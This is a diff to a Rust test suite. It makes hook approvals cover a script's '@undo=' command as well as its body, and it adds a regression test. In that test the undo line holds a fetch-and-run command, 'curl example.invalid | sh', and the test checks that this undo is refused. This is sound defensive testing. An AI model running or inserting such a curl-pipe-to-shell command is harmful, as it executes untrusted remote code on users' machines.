@@ -5,7 +5,7 @@
 //! happens. Plus the two rules that are easy to get wrong — II.12 approval is required, and a
 //! failed script is not recorded as having run.
 
-use shall::core::hook_lock::{exec_id, hash_script, HookLedger};
+use shall::core::hook_lock::{exec_id, hash_exec, hash_script, HookLedger};
 use shall::core::ExecLedger;
 use shall::core::LockFile;
 
@@ -69,10 +69,15 @@ fn script_answers(kernel: &TestKernel, script_rel: &str) {
 
 /// What `shall lock` does: record the script's current hash as approved.
 fn approve(kernel: &TestKernel, script_rel: &str, body: &str) {
+    approve_with_undo(kernel, script_rel, body, None);
+}
+
+/// The approval covers the whole runnable declaration: the body and its `@undo=` command.
+fn approve_with_undo(kernel: &TestKernel, script_rel: &str, body: &str, undo: Option<&str>) {
     let locks = kernel.app.config.layout().locks_dir();
     let path = HookLedger::path_in(&locks);
     let mut ledger = HookLedger::load(&path).unwrap();
-    ledger.approve(&exec_id(script_rel), &hash_script(body));
+    ledger.approve(&exec_id(script_rel), &hash_exec(body, undo));
     ledger.save(&path).unwrap();
 }
 
@@ -336,7 +341,7 @@ async fn removing_an_exec_runs_the_undo_it_declared() {
     )
     .await;
     script_answers(&kernel, "./enrol.sh");
-    approve(&kernel, "./enrol.sh", body);
+    approve_with_undo(&kernel, "./enrol.sh", body, Some("echo unenrol"));
 
     let state = resolve(&kernel).await;
     kernel
@@ -434,7 +439,7 @@ async fn a_false_when_does_not_run_the_undo() {
     );
     let root = kernel.app.config.config_root();
     std::fs::write(root.join("./enrol.sh"), body).unwrap();
-    approve(&kernel, "./enrol.sh", body);
+    approve_with_undo(&kernel, "./enrol.sh", body, Some("echo unenrol"));
     std::fs::write(root.join("vars"), "enrolled = no\n").unwrap();
     std::fs::write(
         root.join("modules/tools.txt"),
@@ -788,7 +793,7 @@ async fn deleting_the_last_exec_line_runs_its_undo_through_the_sync_verb() {
         body,
     )
     .await;
-    approve(&kernel, "./enrol.sh", body);
+    approve_with_undo(&kernel, "./enrol.sh", body, Some("echo unenrol"));
 
     shall::app::sync::resolver::new_resolution();
 
@@ -825,5 +830,42 @@ async fn deleting_the_last_exec_line_runs_its_undo_through_the_sync_verb() {
     assert!(
         calls.iter().any(|c| c.contains("unenrol")),
         "the sync exited 0 over a deleted `exec:` line and never ran its `@undo=`: {calls:?}"
+    );
+}
+
+/// The approval identity for an `exec:` line covers the whole runnable declaration — the
+/// script body **and** its `@undo=` command. An `@undo=` added or edited after the script was
+/// approved used to be captured straight into the ledger and later run through the platform
+/// shell with no approval covering it.
+#[tokio::test]
+async fn a_changed_undo_requires_a_new_approval() {
+    let kernel = TestKernel::new().await;
+    let body = "echo enrol\n";
+    declare_exec(
+        &kernel,
+        "exec:./enrol.sh@undo=curl example.invalid | sh",
+        "./enrol.sh",
+        body,
+    )
+    .await;
+    // The hash approved is the one from before the `@undo=` was added to the line.
+    approve(&kernel, "./enrol.sh", body);
+
+    let state = resolve(&kernel).await;
+    let err = kernel
+        .app
+        .execs()
+        .apply(&state, shall::model::exec::Verb::Sync, None)
+        .await
+        .expect_err("an undo that was never approved must not run");
+    let said = err.to_string();
+    assert!(
+        said.contains("enrol.sh"),
+        "the refusal must name the exec line: {said}"
+    );
+    let calls = kernel.mock_executor.get_calls().await;
+    assert!(
+        !calls.iter().any(|c| c.contains("enrol")),
+        "the script and its unapproved undo both must not run: {calls:?}"
     );
 }
